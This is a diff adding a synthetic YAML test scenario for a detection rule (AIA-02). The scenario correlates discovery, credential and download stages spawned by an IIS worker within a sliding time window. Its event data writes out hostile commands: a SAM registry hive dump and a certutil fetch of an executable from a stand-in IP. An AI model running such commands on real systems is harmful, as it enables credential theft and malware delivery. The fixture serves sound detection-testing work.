@@ -1,0 +1,32 @@
+# Synthetic scenario (review 3, cross-cutting rule 6: windows). Kill-chain stages under the web worker at
+# 0 s (discovery), 60 s (discovery), 130 s (credential) and 170 s (download): the sliding 120 s window ending at 170 s
+# ([50 s, 170 s]) holds three distinct stages. A session anchored on the first event (0 s, max 120 s) splits them
+# into {discovery} and {credential, download} and misses it. AIA-02 must fire (sliding window).
+id: atk24_stage_chain_sliding
+kind: attack
+title: AIA-02 sliding window - stages at 0/60/130/170 s; three distinct stages inside [50, 170] s
+provenance:
+  - 'review 3 (Defender AIA-02 used sessions anchored on the first event)'
+seed: 2424
+domain: corp.example.org
+assets:
+  - {host: web24, ip: 192.0.2.74, site: apps24.example.org, class: C, role: iis, os: WindowsServer2019}
+events:
+  - {t: 0, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c whoami /all', step: VERIFY}
+  - {dt: 0.05, type: process_create, image: whoami.exe, parent_image: cmd.exe, cmdline: 'whoami  /all'}
+  - {t: 60, type: process_create, image: cmd.exe, parent_image: w3wp.exe, cmdline: 'cmd.exe /c net user', step: RECON}
+  - {dt: 0.05, type: process_create, image: net.exe, parent_image: cmd.exe, cmdline: 'net  user'}
+  - {t: 130, type: process_create, image: reg.exe, parent_image: w3wp.exe, cmdline: 'reg.exe save HKLM\SAM C:\Windows\Temp\s.hiv', step: PRIVESC}
+  - {t: 170, type: process_create, image: certutil.exe, parent_image: w3wp.exe, cmdline: 'certutil.exe -urlcache -split -f http://198.51.100.24/t.exe C:\Windows\Temp\t.exe', step: DOWNLOAD}
+expected:
+  aia:
+    - {id: AIA-SEQ, confidence: High, via: [edr], strict: true}
+    - {id: AIA-02, confidence: Medium, via: [edr]}
+  top_confidence: High
+  target_class: C
+  response:
+    A: 'auto: block IP (no expiry, human release), kill process, quarantine file; page now; isolation human-approved (<15 min)'
+    B: 'auto: block IP, kill process tree, quarantine file, recycle app pool; isolation one-click'
+    C: 'auto-isolate + block IP + collect investigation package'
+    D: 'auto-isolate + block IP'
+    E: 'auto-isolate'
